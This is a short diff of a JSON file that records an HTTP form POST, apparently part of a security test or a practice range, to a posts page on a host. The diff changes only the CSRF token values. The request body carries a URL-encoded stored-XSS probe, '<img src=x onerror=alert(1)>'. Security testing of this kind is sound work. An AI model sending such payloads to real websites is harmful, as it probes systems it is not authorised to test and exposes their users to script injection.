@@ -1,8 +1,8 @@
 {
-  "body": "csrfmiddlewaretoken=ZVN3Efl126lIRxqsyGpxBN4I5wHeLzBpv54b57Rv7jUlSvaGOE2RjmwOmMhoBNSr&body=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E",
+  "body": "csrfmiddlewaretoken=VPcLRZ3wPAFDMuIOGqFZSDLnC4sRMFaeSH9RII7VSy3EBY2BEkIlN19KPObjDKFW&body=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E",
   "headers": {
     "Content-Type": "application/x-www-form-urlencoded",
-    "Cookie": "csrftoken=hfVk9T3SxJCXeEDXMfOxBbCAZkfYyNiaNpcsALzmCWbAfCnb2drRjK4GgAP8o1zc",
+    "Cookie": "csrftoken=uqjrHF92equXtwsd9EBC3QVp6oniYMIYrigxyodrhoSYi0M07yEYYejMj86KPRdG",
     "Origin": "http://w1.range.fsl.aps.or.kr",
     "Referer": "http://w1.range.fsl.aps.or.kr/posts/1/"
   },
